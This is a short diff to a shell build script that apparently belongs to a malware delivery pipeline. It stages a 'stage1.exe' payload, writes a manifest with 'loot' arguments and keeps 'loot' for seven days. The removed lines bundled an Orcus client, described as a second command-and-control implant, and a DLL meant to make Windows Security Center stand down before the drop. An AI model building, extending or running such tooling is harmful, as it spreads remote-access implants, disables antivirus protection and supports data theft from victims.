@@ -62,23 +62,8 @@ fi
 cp -f "$ROOT/out/stage1.exe" "$OUT/"
 ln -sfn "$OUT/stage1.exe" "$PAYLOAD/current.exe"
 
-# Orcus client (second C2 implant) rides every build; stage 2 drops it.
-if [[ -f "$ROOT/base/orcus_client.exe" ]]; then
-    cp -f "$ROOT/base/orcus_client.exe" "$OUT/orcus.exe"
-    ORCUS_ARG=(--orcus "/$BUILD_ID/orcus.exe")
-else
-    ORCUS_ARG=()
-fi
-# WSC stand-down DLL: stage 2 runs it in a hidden host before the Orcus drop.
-if [[ -f "$ROOT/base/wsc_av.dll" ]]; then
-    cp -f "$ROOT/base/wsc_av.dll" "$OUT/wsc.dll"
-    WSC_ARG=(--wsc "/$BUILD_ID/wsc.dll")
-else
-    WSC_ARG=()
-fi
-
 python3 "$ROOT/tools/write_manifest.py" \
-    --build-id "$BUILD_ID" --launch "$LAUNCH" "${LOOT_ARG[@]}" "${ORCUS_ARG[@]}" "${WSC_ARG[@]}" \
+    --build-id "$BUILD_ID" --launch "$LAUNCH" "${LOOT_ARG[@]}" \
     --out "$PAYLOAD/manifest.txt"
 
 # Prune: keep 48h of previous builds, 7 days of loot.
